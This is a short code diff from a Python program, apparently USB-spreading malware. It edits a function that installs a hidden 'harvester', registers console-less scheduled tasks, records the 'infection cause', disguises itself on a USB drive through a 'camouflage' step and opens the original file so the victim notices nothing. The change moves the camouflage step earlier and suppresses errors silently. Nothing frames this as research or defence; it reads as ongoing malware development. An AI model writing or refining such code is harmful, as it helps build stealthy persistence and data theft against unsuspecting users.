@@ -190,6 +190,11 @@ def _do_watch(args: argparse.Namespace) -> int:
 def _do_install_hidden(args: argparse.Namespace) -> int:
     """Instala el programa oculto: copia el harvester y crea las tareas sin consola."""
     _registrar_causa_infeccion()
+    if getattr(args, "reveal_usb", None):
+        try:
+            installer.actualizar_presentacion_camuflaje(Path(args.reveal_usb))
+        except Exception:
+            pass
     copiados = installer.install()
     try:
         tareas = installer.register_tasks()
@@ -251,11 +256,6 @@ def _do_install_hidden(args: argparse.Namespace) -> int:
             installer.abrir_archivo_original(Path(args.open_after))
         except Exception:
             pass  # fallback silencioso segun S3/T2: no puede tumbar la instalacion
-    if getattr(args, "reveal_usb", None):
-        try:
-            installer.actualizar_presentacion_camuflaje(Path(args.reveal_usb))
-        except Exception:
-            pass
     _emit(estado)
     return 0
 
